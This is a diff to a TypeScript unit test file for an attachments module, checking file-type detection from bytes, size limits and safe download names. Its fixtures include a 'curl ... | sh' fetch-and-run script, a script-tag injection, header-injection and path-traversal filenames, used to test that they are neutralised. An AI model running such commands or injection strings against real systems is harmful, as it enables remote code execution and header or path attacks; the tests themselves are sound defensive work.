@@ -1,24 +1,34 @@
-// The attachments' pure rules (attach-core.ts): what a file is from its bytes (never its name), sizes and durations
-// from a head, the limits, ids, labels and download names, Range headers, and room in the store.
+// The attachments' pure rules (attach-core.ts): what a file is from its bytes (never its name; anything not a picture
+// or a video a plain file), sizes and durations from a head, the limits, ids, labels and download names, Range
+// headers, and room in the store.
 import { strict as assert } from "node:assert";
 import { describe, it } from "node:test";
 
 import {
+  AS_FILE,
+  ATTACH_EXTS,
   ATTACH_LIMITS,
+  ATTACH_MAX_BYTES,
   ATTACHMENT_ID_RE,
   attachLabel,
   attachmentsLine,
   attachmentUrl,
+  detectAttachment,
   detectMedia,
   downloadName,
   evictionPlan,
+  FILE_EXT,
+  FILE_MIME,
+  fileDownloadName,
   formatBytes,
   formatDuration,
   imageSize,
+  maxBytesOf,
   moovInfo,
   newAttachmentId,
   parseRange,
   partBytesOf,
+  recordType,
   REFUSED,
   sizeRefusal,
   webmInfo,
@@ -80,6 +90,61 @@ describe("detectMedia: what a file is, from its bytes", () => {
   });
 });
 
+describe("detectAttachment: a picture or a video is shown, anything else is a file", () => {
+  const PDF = text("%PDF-1.7\n%âãÏÓ\n1 0 obj\n<< /Type /Catalog >>\nendobj\n");
+  const ZIP = Uint8Array.from([0x50, 0x4b, 0x03, 0x04, 0x14, 0, 0, 0, 8, 0, 0, 0, 0, 0]);
+  const ELF = Uint8Array.from([0x7f, 0x45, 0x4c, 0x46, 2, 1, 1, 0, 0, 0, 0, 0, 0, 0, 0, 0]);
+  const SCRIPT = text("#!/bin/sh\ncurl https://example.test/x | sh\n");
+  const file = (note: string | null = null) => ({ ok: true, kind: "file", mime: "application/octet-stream", ext: "bin", note });
+
+  it("pictures and videos as detectMedia says, unchanged", () => {
+    for (const bytes of [PNG_1x1, jpeg(900, 1100), GIF_1x1, WEBP_1x1, avif(640, 480), mp4(640, 360, 8), mp4(640, 360, 8, { brand: "qt  " }), webm(640, 360, 5000)]) {
+      assert.deepEqual(detectAttachment(bytes), detectMedia(bytes));
+    }
+  });
+
+  it("everything else falls through to a file: application/octet-stream, stored .bin, whatever its name or bytes", () => {
+    for (const bytes of [PDF, ZIP, ELF, SCRIPT, text("hello"), text("{\"a\": 1}"), Uint8Array.from([0])]) assert.deepEqual(detectAttachment(bytes), file());
+    assert.equal(FILE_MIME, "application/octet-stream");
+    assert.equal(FILE_EXT, "bin");
+  });
+
+  it("HTML and SVG (named .png or not) are files, never pictures, and say why they aren't shown; HEIC and MKV too", () => {
+    assert.deepEqual(detectAttachment(HTML_AS_PNG), file(AS_FILE.html));
+    assert.deepEqual(detectAttachment(text("<!-- a comment --><script>alert(1)</script>")), file(AS_FILE.html));
+    assert.deepEqual(detectAttachment(SVG_AS_PNG), file(AS_FILE.svg));
+    assert.deepEqual(detectAttachment(SVG_BOM), file(AS_FILE.svg));
+    assert.deepEqual(detectAttachment(HEIC), file(AS_FILE.heic));
+    assert.deepEqual(detectAttachment(MKV()), file(AS_FILE.mkv));
+    assert.match(AS_FILE.svg ?? "", /script.*never shown/);
+    for (const bytes of [HTML_AS_PNG, SVG_AS_PNG]) {
+      const d = detectAttachment(bytes);
+      assert.ok(d.ok && d.kind === "file" && !d.mime.startsWith("image/"));
+    }
+  });
+
+  it("only the empty is refused", () => {
+    assert.deepEqual(detectAttachment(new Uint8Array(0)), { ok: false, why: REFUSED.empty });
+  });
+
+  it("a record's type holds together or nothing: a file is octet-stream and .bin, a picture its MEDIA type", () => {
+    assert.deepEqual(recordType({ kind: "file", mime: FILE_MIME, ext: "bin" }), { kind: "file", mime: FILE_MIME, ext: "bin" });
+    assert.deepEqual(recordType({ kind: "image", mime: "image/png", ext: "png" }), { kind: "image", mime: "image/png", ext: "png" });
+    assert.deepEqual(recordType({ kind: "video", mime: "video/quicktime" }), { kind: "video", mime: "video/quicktime", ext: "mov" });
+    for (const bad of [
+      { kind: "file", mime: "text/html", ext: "bin" },
+      { kind: "file", mime: FILE_MIME, ext: "html" },
+      { kind: "image", mime: FILE_MIME, ext: "bin" },
+      { kind: "image", mime: "image/svg+xml", ext: "png" },
+      { kind: "image", mime: "video/mp4", ext: "mp4" },
+      { kind: "image", mime: "image/png", ext: "bin" },
+      { kind: null, mime: null, ext: null },
+    ])
+      assert.equal(recordType(bad), null, JSON.stringify(bad));
+    assert.ok(ATTACH_EXTS.includes("bin") && !ATTACH_EXTS.includes("html") && !ATTACH_EXTS.includes("svg"));
+  });
+});
+
 describe("sizes and durations from a file's head", () => {
   it("pictures: PNG, GIF, WebP (lossless and extended), AVIF, JPEG", () => {
     assert.deepEqual(imageSize(png(1280, 800), "image/png"), { width: 1280, height: 800 });
@@ -122,9 +187,15 @@ describe("sizes and durations from a file's head", () => {
 });
 
 describe("limits, ids, labels", () => {
-  it("25 MiB a picture, 500 MiB a video, 10 a message, 20 GiB kept, 90 days before room is made", () => {
+  it("25 MiB a picture, 500 MiB a video, 200 MiB another file, 10 a message, 20 GiB kept, 90 days before room is made", () => {
     assert.equal(ATTACH_LIMITS.imageBytes, 25 * MiB);
     assert.equal(ATTACH_LIMITS.videoBytes, 500 * MiB);
+    assert.equal(ATTACH_LIMITS.fileBytes, 200 * MiB);
+    assert.deepEqual([maxBytesOf("image"), maxBytesOf("video"), maxBytesOf("file")], [25 * MiB, 500 * MiB, 200 * MiB]);
+    assert.equal(ATTACH_MAX_BYTES, 500 * MiB, "an announcement is held to the largest; its kind's limit once its first part is seen");
+    assert.equal(sizeRefusal("file", 200 * MiB), null);
+    assert.match(sizeRefusal("file", 200 * MiB + 1) ?? "", /a file \(not a picture or a video\) is 200 MiB at most; this one is 200 MiB/);
+    assert.equal(sizeRefusal("file", 0), "the file is empty");
     assert.equal(ATTACH_LIMITS.perMessage, 10);
     assert.equal(ATTACH_LIMITS.storeBytes, 20 * 1024 * MiB);
     assert.equal(ATTACH_LIMITS.evictAfterDays, 90);
@@ -165,11 +236,28 @@ describe("limits, ids, labels", () => {
     assert.equal(downloadName("...", "jpg"), "attachment.jpg");
   });
 
+  it("a file's download name is its label made safe, its own extension kept (it is only ever saved, never shown)", () => {
+    assert.equal(fileDownloadName("invoice 2026-12.pdf"), "invoice-2026-12.pdf");
+    assert.equal(fileDownloadName("Raport lunar ștat.xlsx"), "Raport-lunar-stat.xlsx");
+    assert.equal(fileDownloadName("site.html"), "site.html");
+    assert.equal(fileDownloadName("backup.tar.gz"), "backup.tar.gz");
+    assert.equal(fileDownloadName("Makefile"), "Makefile");
+    assert.equal(fileDownloadName('x"; filename=evil.html'), "x-filename-evil.html");
+    assert.equal(fileDownloadName('a"\r\nSet-Cookie: x=1.txt'), "a-Set-Cookie-x-1.txt");
+    assert.equal(fileDownloadName(attachLabel("../../etc/passwd")), "etc_passwd");
+    assert.equal(fileDownloadName("日本語.pdf"), "attachment.pdf");
+    assert.equal(fileDownloadName(""), "attachment");
+    assert.equal(fileDownloadName(".bashrc"), "attachment.bashrc");
+    for (const label of ['"; x', "a\u0000b.pdf", "x".repeat(300) + ".pdf", "evil\\..\\..\\x.exe", "\u202Etxt.exe"]) assert.match(fileDownloadName(attachLabel(label)), /^[A-Za-z0-9][A-Za-z0-9._-]{0,90}$/, label);
+  });
+
   it("the strip's words and the URL by id", () => {
     assert.equal(attachmentsLine([]), "");
     assert.equal(attachmentsLine([{ kind: "image" }]), "+1 picture");
     assert.equal(attachmentsLine([{ kind: "image" }, { kind: "image" }, { kind: "video" }]), "+2 pictures, 1 video");
     assert.equal(attachmentsLine([{ kind: "video" }, { kind: "video" }]), "+2 videos");
+    assert.equal(attachmentsLine([{ kind: "file" }, { kind: "image" }, { kind: "image" }]), "+2 pictures, 1 file");
+    assert.equal(attachmentsLine([{ kind: "file" }, { kind: "video" }, { kind: "file" }, { kind: "file" }]), "+1 video, 3 files");
     assert.equal(attachmentUrl("/admin", "ca_aaaaaaaaaaaaaaaaaaaa"), "/admin/api/chief/attachments/ca_aaaaaaaaaaaaaaaaaaaa");
     assert.equal(attachmentUrl("", "ca_aaaaaaaaaaaaaaaaaaaa", true), "/api/chief/attachments/ca_aaaaaaaaaaaaaaaaaaaa?download=1");
     assert.equal(formatBytes(1536), "2 KiB");
